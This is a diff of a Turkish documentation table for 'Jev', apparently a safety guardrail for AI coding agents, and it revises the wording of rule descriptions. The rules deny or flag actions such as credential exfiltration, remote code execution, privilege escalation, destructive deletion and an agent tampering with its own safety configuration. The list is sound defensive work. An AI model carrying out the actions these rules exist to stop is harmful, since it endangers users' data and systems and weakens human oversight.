-| Ad | Mod | Kullanıcı geçersiz kılabilir | Jev hangi konuyu kontrol eder |
+| Ad | Mode | Kullanıcı geçersiz kılabilir | Jev ne kontrol eder |
 | --- | --- | --- | --- |
-| `destructive-deletion` | deny | evet | Yeniden oluşturulamayan verileri kalıcı olarak silme. |
+| `destructive-deletion` | deny | evet | Yeniden üretilemeyecek verileri kalıcı olarak silme. |
 | `production-infra-change` | deny | evet | Canlı altyapıyı değiştirme. |
-| `git-history-rewrite` | deny | evet | Paylaşılan git geçmişini yeniden yazma veya atma. |
-| `push-to-protected-branch` | instruct | evet | Korumalı bir dala doğrudan itme. |
-| `commit-on-protected-branch` | instruct | evet | Korumalı bir dala doğrudan işleme. |
+| `git-history-rewrite` | deny | evet | Shared git geçmişini yeniden yazma veya atma. |
+| `push-to-protected-branch` | instruct | evet | Doğrudan protected branch'e push etme. |
+| `commit-on-protected-branch` | instruct | evet | Protected branch'te doğrudan commit etme. |
 | `secret-exposure` | deny | evet | Kimlik bilgilerini okuma veya kopyalama. |
-| `credential-exfiltration` | deny | hayır | Sırları veya özel dosyaları makineden gönderme. |
-| `remote-code-execution` | deny | evet | İnternetten indirilen kodu çalıştırma. |
+| `credential-exfiltration` | deny | hayır | Sır veya private dosyaları makineden gönderme. |
+| `remote-code-execution` | deny | evet | İnternetten indirilen kod çalıştırma. |
 | `privilege-escalation` | deny | evet | Yükseltilmiş ayrıcalıklarla çalıştırma. |
-| `database-destruction` | deny | evet | Veritabanı verilerini yok etme veya kitle değiştirme. |
+| `database-destruction` | deny | evet | Veritabanı verisini yok etme veya toplu değiştirme. |
 | `read-outside-workspace` | instruct | evet | Proje dışındaki dosyaları okuma. |
-| `agent-config-tampering` | deny | hayır | Aracının kendi güvenlik yapılandırmasını değiştirme. |
-| `system-modification` | instruct | evet | Sistemi proje dışında değiştirme. |
-| `env-secrets-dump` | instruct | evet | Ortam gizliliklerini yazdırma. |
-| `external-destructive-action` | deny | evet | Dış araç aracılığıyla geri alınamaz bir eylem. |
-| `external-data-egress` | instruct | evet | Özel verileri dış araçla gönderme. |
+| `agent-config-tampering` | deny | hayır | Acentenin kendi güvenlik yapılandırmasını değiştirme. |
+| `system-modification` | instruct | evet | Proje dışında sistemi değiştirme. |
+| `env-secrets-dump` | instruct | evet | Ortam sırlarını yazdırma. |
+| `external-destructive-action` | deny | evet | Dış araç aracılığıyla geri alınamayan işlem. |
+| `external-data-egress` | instruct | evet | Dış araçla private veri gönderme. |
